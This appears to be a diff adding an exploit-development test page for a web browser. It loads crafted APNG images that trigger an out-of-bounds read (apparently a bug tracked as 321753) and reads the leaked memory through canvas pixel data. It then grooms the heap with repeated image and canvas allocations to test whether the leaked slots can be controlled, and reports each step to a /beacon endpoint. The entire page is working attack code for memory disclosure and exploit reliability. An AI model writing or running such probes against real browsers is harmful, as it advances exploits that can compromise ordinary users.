@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>V981A APNG 321753 OOB - image/canvas churn groom confirm (A, ref B assets)</title>
+</head><body>
+<pre id="out">V981A (A, SA) - APNG 321753 OOB window confirm with *image/canvas/decode* churn grooming (NOT AB/typed-array spray). References B assets read-only (/probes/canvas-uaf/v940b_off*.apng). Goal: observe whether variable slots correlate with decoder/image churn (controllability signal) vs remain uncontrolled/noise. V963B/V971B showed no marker control via AB/typed spray. Step-beaconed. No SB modification.</pre>
+<script>
+(function(){
+  'use strict';
+  var O=document.getElementById('out');
+  function say(s){try{O.textContent+='\n'+s;}catch(e){}}
+  var run="r"+Date.now().toString(36)+"-"+Math.random().toString(36).slice(2,8);
+  function bks(stage,body){ var msg=String(body==null?'':body).slice(0,900);
+    try{ var x=new XMLHttpRequest(); x.open('POST','/beacon/V981A-'+stage+'/'+run,false);
+      x.setRequestHeader('Content-Type','text/plain;charset=utf-8'); x.send(msg);}catch(e){}
+    say(stage+': '+msg);
+  }
+  function err(e){ return (e&&e.name)?(e.name+'|'+String(e.message||'').slice(0,160)):String(e); }
+  function done(r){ bks('DONE', r||'complete'); }
+  window.onerror=function(m,s,l){ bks('ERR','onerror:'+String(m)+'@'+l); };
+  function hx(n){ var s=(n&255).toString(16); return s.length<2?'0'+s:s; }
+  function pxh(d,w,x,y){ var i=(y*w+x)*4; return hx(d[i])+hx(d[i+1])+hx(d[i+2])+hx(d[i+3]); }
+  function loadImg(src,n){ return new Promise(function(res,rej){ var im=new Image(); im.onload=function(){res(im)}; im.onerror=function(){rej(new Error('load-fail:'+src))}; im.src=src+'?cb='+Date.now()+'_'+n+'_'+Math.random(); }); }
+
+  var xs=[]; for(var x=14;x<=26;x++) xs.push(x);
+  var rows=[0,1,2,15,16];
+  var keep=[];
+  function slotKey(name,y,x){ return name+'|y'+y+'|x'+x; }
+  var baseline={};
+
+  function scan(name,src,pass){
+    bks('T-PRE',name+'|'+pass);
+    return loadImg(src,pass).then(function(im){
+      var c=document.createElement('canvas'); c.width=64; c.height=64;
+      var ctx=c.getContext('2d'); ctx.clearRect(0,0,64,64); ctx.drawImage(im,0,0);
+      var d=ctx.getImageData(0,0,64,64).data;
+      var changed=0, total=0;
+      for(var ri=0;ri<rows.length;ri++){
+        var y=rows[ri], parts=[];
+        for(var xi=0;xi<xs.length;xi++){
+          var x=xs[xi], v=pxh(d,64,x,y); parts.push(x+'='+v);
+          var k=slotKey(name,y,x); total++;
+          if(pass==='base') baseline[k]=v;
+          else if(baseline[k]!==undefined && baseline[k]!==v) changed++;
+        }
+        bks('R',name+'|'+pass+'|y'+y+'|'+parts.join(' '));
+      }
+      bks('W',name+'|'+pass+'|chg='+changed+'/'+total);
+      say('W '+name+' '+pass+' chg='+changed+'/'+total);
+    }).catch(function(e){ bks('T-ERR',name+'|'+pass+'|'+String(e&&e.message||e).slice(0,140)); });
+  }
+
+  function imageChurn(round){
+    // decode/image/canvas churn (not AB spray): vary allocation patterns in image/bitmap paths
+    bks('G-PRE','round='+round);
+    var imgs=[], cvs=[];
+    try{
+      var srcs=['/probes/canvas-uaf/v940b_off0.apng','/probes/canvas-uaf/v940b_off2.apng','/probes/canvas-uaf/v946b_f64_fr16.apng'];
+      for(var i=0;i<24;i++){
+        var im=new Image(); im.src=srcs[i%srcs.length]+'?g='+round+'_'+i+'_'+Math.random(); imgs.push(im);
+      }
+      for(var j=0;j<16;j++){
+        var c=document.createElement('canvas'); c.width=(j%3===0)?64:(j%3===1)?128:32; c.height=64;
+        var ctx=c.getContext('2d'); ctx.fillStyle='rgba('+((j*17)&255)+','+((j*53)&255)+',0,1)';
+        ctx.fillRect(0,0,c.width,c.height);
+        try{ ctx.getImageData(0,0,Math.min(c.width,64),64); }catch(e){}
+        cvs.push(c);
+      }
+      // extra offscreen-ish pressure via many small canvases
+      for(var k=0;k<20;k++){ var c2=document.createElement('canvas'); c2.width=16; c2.height=16; c2.getContext('2d').fillRect(0,0,16,16); cvs.push(c2); }
+    }catch(e){ bks('G-ERR',err(e)); }
+    keep.push({imgs:imgs,cvs:cvs});
+    if(keep.length>6) keep.splice(0, keep.length-6);
+    bks('G-OK','round='+round+' imgs='+imgs.length+' cvs='+cvs.length+' keepRounds='+keep.length);
+  }
+
+  (async function(){
+    bks('BOOT','APNG OOB (321753, 14.20) image-groom confirm; refs v940b_off0/off2; run='+run);
+    await scan('off0','/probes/canvas-uaf/v940b_off0.apng','base');
+    await scan('off2','/probes/canvas-uaf/v940b_off2.apng','base');
+    bks('BASE-DONE','captured');
+    imageChurn(1);
+    await scan('off0','/probes/canvas-uaf/v940b_off0.apng','g1');
+    await scan('off2','/probes/canvas-uaf/v940b_off2.apng','g1');
+    imageChurn(2);
+    await scan('off0','/probes/canvas-uaf/v940b_off0.apng','g2');
+    await scan('off2','/probes/canvas-uaf/v940b_off2.apng','g2');
+    // release churn and rescan
+    keep=[]; bks('REL','released groom');
+    await scan('off0','/probes/canvas-uaf/v940b_off0.apng','rel');
+    bks('DONE','complete; compare chg across base/g1/g2/rel: correlated/structured change => controllability signal; random/invariant => uncontrolled disclosure');
+    say('done run='+run);
+  })();
+})();
+</script></body></html>
